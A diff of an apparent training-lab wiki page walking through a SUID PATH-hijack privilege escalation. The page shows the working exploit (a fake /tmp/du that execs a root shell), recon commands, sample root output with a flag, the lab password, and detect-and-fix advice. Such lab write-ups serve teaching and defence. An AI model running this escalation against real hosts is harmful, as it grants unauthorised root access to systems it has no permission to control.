@@ -1,77 +1,67 @@
 # C04 · Station A — SUID trigger · ★★☆☆
 
 > **Chapter:** [[Chapter-04-Overview]] · **Next:** [[C04-Station-B-Cron-PATH]]
-> **Play it on:** `hollow-fileproc-01` (`target-suid`), not on the PATH host
-> **Full walkthrough:** [[C01-Station-C-PATH-Hijack]]
-> **In one line:** setuid `logstats` calls `du` with no slash. Your `du`, placed first on `PATH`, runs as root.
+> **Host:** `hollow-fileproc-01` (`target-suid`) · **Target:** `/usr/local/bin/logstats` (SUID root)
+> **The bug:** setuid `logstats` calls `du` by its bare name, so a `du` you place first on `PATH` runs as root.
 
-This station is already planted in Chapter 01. The page there is the long version. This page is the same bug, named as the first PATH trigger.
+The SUID face of PATH hijacking — you already ran it as [[C01-Station-C-PATH-Hijack]]; here it is named as the first PATH trigger. It is **not** on the ops host — play it on `target-suid`.
 
 ---
 
-## 1. Mission brief
-
-`/usr/local/bin/logstats` is setuid root and asks the shell to run `du`. You do not edit the binary. You give the shell a `du` of your own and make sure that name is found first.
-
-## 2. Recon
+## 1. Exploit — do this first
 
 ```bash
-ssh labuser1@target-suid    # password: password123
-find / -perm -u=s -type f 2>/dev/null
-strings /usr/local/bin/logstats | grep du
+labuser1@target-suid:~$ echo '#!/bin/sh' > /tmp/du
+labuser1@target-suid:~$ echo 'exec /bin/sh -p' >> /tmp/du
+labuser1@target-suid:~$ chmod +x /tmp/du
+labuser1@target-suid:~$ PATH=/tmp:$PATH /usr/local/bin/logstats
+sh-5.2# id
+uid=0(root) gid=0(root) groups=0(root),1001(labuser1)
+sh-5.2# cat /root/flag.txt
+R2R{su1d_b1ts_are_forever_check_your_perms}
 ```
 
-The binary is `-rwsr-xr-x` and owned by root. `strings` shows `du` with no `/usr/bin` in front of it.
+| Token | What it does |
+|---|---|
+| `/tmp/du` | your fake `du` — just `exec /bin/sh -p`; `/tmp` is writable |
+| `PATH=/tmp:$PATH` | puts `/tmp` first for this one command, so `du` resolves to yours |
+| `/usr/local/bin/logstats` | the SUID-root binary; it runs `du` by bare name |
+| `-p` | harmless here but **not required** — `logstats` does `setuid(0)`, so the process is already real uid 0 (see §3) |
 
-## 3. The flaw
+---
 
-A setuid program that calls a short name inherits the caller's `PATH` for that lookup. First match wins, and the match runs with the setuid effective uid.
-
-## 4. The exploit — see it first
-
-```mermaid
-flowchart LR
-    A["<b>logstats</b><br/>setuid root<br/>calls du"] --> B["<b>Your /tmp/du</b><br/>first on PATH"]
-    B --> C["<b>uid=0</b><br/>/bin/sh -p"]
-    classDef attack fill:#c0392b,stroke:#e74c3c,stroke-width:3px,color:#ffffff
-    classDef root fill:#27ae60,stroke:#2ecc71,stroke-width:3px,color:#ffffff
-    class A,B attack
-    class C root
-```
+## 2. How you find it
 
 ```bash
-echo '#!/bin/sh' > /tmp/du
-echo 'exec /bin/sh -p' >> /tmp/du
-chmod +x /tmp/du
-PATH=/tmp:$PATH /usr/local/bin/logstats
-id
-cat /root/flag.txt
+labuser1@target-suid:~$ find / -perm -u=s -type f 2>/dev/null
+/usr/local/bin/logstats
+labuser1@target-suid:~$ ls -l /usr/local/bin/logstats
+-rwsr-xr-x 1 root root ... /usr/local/bin/logstats
+labuser1@target-suid:~$ strings /usr/local/bin/logstats | grep -i du
+du -sh /var/log ...
 ```
 
-`-p` is required. A setuid shell drops the extra uid without it.
+The `s` bit means a root EUID; `strings` shows `du` with no leading `/`, so the lookup is yours to win.
 
-## 5. Why it works
+## 3. Why it works
 
-The kernel runs `logstats` as root because of the setuid bit. The program then asks `/bin/sh` to run the word `du`. The shell searches `$PATH`. `/tmp` is first, so `/tmp/du` runs as root.
+`logstats` runs `setuid(0); setgid(0);` then `system("du -sh /var/log …")`, which is `/bin/sh -c "du …"`. The shell searches `$PATH` left to right and runs the first `du` it finds — yours. Because `logstats` set the **real** uid to 0, your `du` (and the shell it execs) is full root, so `-p` is not strictly needed. The whole left-to-right derivation lives on [[C01-Station-C-PATH-Hijack]].
 
-## 6. Pitfalls
+## 4. Pitfalls
 
-- Forgetting `chmod +x` means the shell skips your file and runs `/usr/bin/du`.
-- Forgetting `-p` gives a shell that looks like yours, not root.
-- `PATH=/tmp:$PATH` applies to that one command. Your later prompt is unchanged.
+- Forgetting `chmod +x /tmp/du` → the shell skips your file and runs `/usr/bin/du`.
+- Naming the file anything but `du` misses; the binary looks up that exact name.
+- `PATH=/tmp:$PATH` applies to that one command only; your prompt's `PATH` is unchanged.
 
-## 7. Blue team: detect
+## 5. Detect & fix
 
-```bash
-find / -perm -u=s -type f -exec strings {} \; 2>/dev/null | grep -E '^[a-z]+$'
-```
+- **Detect:** flag any SUID binary that shells out to a bare command name — `find / -perm -4000 -type f`, then review each for `system(`/`popen(` with bare names. Full recipes in [[Blue-Team-Playbook]].
+- **Fix:** call `/usr/bin/du` by absolute path (or `execve` with a clean `PATH`), and drop the SUID bit if the tool does not need it. Deeper hardening in [[Blue-Team-Playbook]].
 
-A setuid binary whose strings include a short command name is the finding.
+## 6. What you learned
 
-## 8. Blue team: fix
+- A SUID binary that runs a bare command name hands you the lookup — same root cause (CWE-426) as the cron, sudo, and service triggers in this chapter.
+- `-p` matters only when a binary raises EUID but not UID; `logstats` raises both, so plain `/bin/sh` is already root.
+- Next trigger is the same search on a clock: [[C04-Station-B-Cron-PATH]].
 
-Call `/usr/bin/du` inside the program. Drop the setuid bit if the tool does not need it.
-
-## 9. What you learned
-
-A short name inside a privileged program is a search you can win. The next station is the same search on a timer: [[C04-Station-B-Cron-PATH]].
+> Next: [[C04-Station-B-Cron-PATH]] · Related: [[C01-Station-C-PATH-Hijack]] · [[Blue-Team-Playbook]]
